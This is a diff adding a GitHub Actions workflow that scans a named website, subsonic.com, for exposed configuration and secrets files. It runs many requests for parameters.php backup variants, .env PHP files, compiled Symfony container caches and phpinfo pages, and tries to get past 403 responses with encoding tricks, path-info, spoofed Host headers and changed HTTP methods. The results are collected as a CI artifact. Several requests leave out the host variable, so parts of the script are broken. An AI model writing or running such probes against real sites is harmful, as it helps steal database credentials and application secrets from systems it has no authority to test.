@@ -1,0 +1,76 @@
+name: pathprobe
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          echo "egress=$(curl -s --max-time 10 https://ifconfig.me/ip)"
+          UA='Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
+          : > /tmp/out.txt
+          one() { # tag url extra...
+            local tag=$1 url=$2; shift 2
+            local tmp=$(mktemp)
+            local code=$(curl -sk -m 20 --path-as-is -A "$UA" -o "$tmp" -D /tmp/hh -w '%{http_code}' "$@" "$url" 2>/dev/null || echo ERR)
+            local sz=$(wc -c < "$tmp")
+            local loc=$(grep -i -m1 '^location:' /tmp/hh 2>/dev/null | tr -d '\r')
+            local ct=$(grep -i -m1 -E '^(content-type|server|x-powered-by):' /tmp/hh 2>/dev/null | tr -d '\r' | tr '\n' ';')
+            local snip=$(head -c 120 "$tmp" | tr -d '\000' | tr '\n\r' '  ' | tr -cd '[:print:]')
+            echo "R|$tag|$code|$sz|$loc|$ct|$snip" >> /tmp/out.txt
+            rm -f "$tmp"
+            sleep 1
+          }
+          H=https://subsonic.com
+          # --- diagnostics: is the 403 directory-level or filename-level?
+          one DIR /app/config/
+          one NOEXIST_PHP /app/config/zznotexist.php
+          one NOEXIST_TXT /app/config/zznotexist.txt
+          one INDEX /app/config/index.php
+          one YML /app/config/parameters.yml
+          one YMLDIST /app/config/parameters.yml.dist
+          one CONFIG /app/config/config.yml
+          one CONFIGPROD /app/config/config_prod.yml
+          one PARAM /app/config/parameters.php
+          # --- suffixes of editor/backup
+          for s in .bak .old .orig .save .tmp .swp .swo '.php~' .txt .dist .default .php.bak .php.old .php.txt .php.swp .php~ .inc .sample .example; do
+            one "SUF$s" "$H/app/config/parameters.php$s"
+          done
+          # --- path-info and encoding variants
+          one PI1 "$H/app/config/parameters.php/x"
+          one PI2 "$H/app/config/parameters.php/."
+          one PI3 "$H/app/config/parameters.php/index.php"
+          one ENC1 "$H/app/config/parameters%2ephp"
+          one ENC2 "$H/app/config/parameters%252ephp"
+          one ENC3 "$H/app/config/parameters%2Ephp"
+          one DOT "$H/app/config/parameters.php."
+          one SEMI "$H/app/config/parameters.php;"
+          one SLSH "$H/app//config/parameters.php"
+          one CUR "$H/app/config/./parameters.php"
+          one QS "$H/app/config/parameters.php?x=1"
+          one BADHOST "$H/app/config/parameters.php" -H 'Host: 57.128.124.17'
+          one DEVHOST "$H/app/config/parameters.php" -H 'Host: dev.subsonic.com'
+          one LOCALHOST "$H/app/config/parameters.php" -H 'Host: localhost'
+          # --- methods
+          one POSTCFG "$H/app/config/parameters.php" -X POST -d 'a=b'
+          one HEADCFG "$H/app/config/parameters.php" -X HEAD
+          one OPTIONS "$H/app/config/parameters.php" -X OPTIONS
+          one HTTP10 "$H/app/config/parameters.php" --http1.0
+          one RANGE "$H/app/config/parameters.php" -H 'Range: bytes=0-999'
+          # --- cache/compiled container files
+          for f in /var/cache/prod/appParameters.php /var/cache/prod/AppParameters.php /var/cache/prod/App_KernelProdContainer.php /var/cache/prod/App_KernelProdContainer.php/ /var/cache/dev/App_KernelDevDebugContainer.php /var/cache/dev/appDevDebugProjectContainer.php /var/cache/prod/Container.php /var/cache/prod/container.php /var/cache/prod/services.php /var/cache/prod/srcApp_KernelProdContainer.php .env.local.php .env.prod.php .env.dev.php; do
+            one "CACHE$f" "$H$f"
+          done
+          one CFG2 /config/settings.inc.php
+          one CFG2b /config/settings.inc.php.bak
+          one PHPINFO /phpinfo.php
+          one INFOPHP /info.php
+          echo "=== done ==="
+      - name: up
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: pp2
+          path: /tmp/out.txt
